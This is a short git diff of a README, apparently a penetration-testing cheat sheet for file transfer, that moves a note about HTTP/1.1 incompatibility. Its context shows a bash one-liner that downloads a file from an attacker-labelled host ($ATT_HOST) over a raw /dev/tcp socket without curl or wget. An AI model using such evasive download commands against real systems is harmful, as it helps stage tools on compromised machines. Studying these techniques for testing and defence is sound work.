@@ -22,6 +22,8 @@ tools=("bash" "curl" "lwp-download" "nc" "nc.traditional" "nmap" "openssl" "pip"
 
 TESTED ON: Kali 2023.2
 
+**NOTE**: not working with `HTTP/1.1`
+
 ### (HTTP)
 
 **1. [CLIENT] open terminal session**
@@ -42,8 +44,6 @@ export RFILE=testfile_200MB;
 ```
 bash -c '{ echo -ne "GET $ATT_PATH$RFILE HTTP/1.0\r\nHost: $ATT_HOST:$ATT_PORT\r\n\r\n" 1>&3; cat 0<&3; } 3<>/dev/tcp/$ATT_HOST/$ATT_PORT | { while read -r; do [ "$REPLY" = "$(echo -ne "\r")" ] && break; done; cat; } > $PWD/$RFILE'; md5sum $PWD/$RFILE;
 ```
-
-**NOTE**: not working with `HTTP/1.1`
 
 <p align="center">
   <kbd>
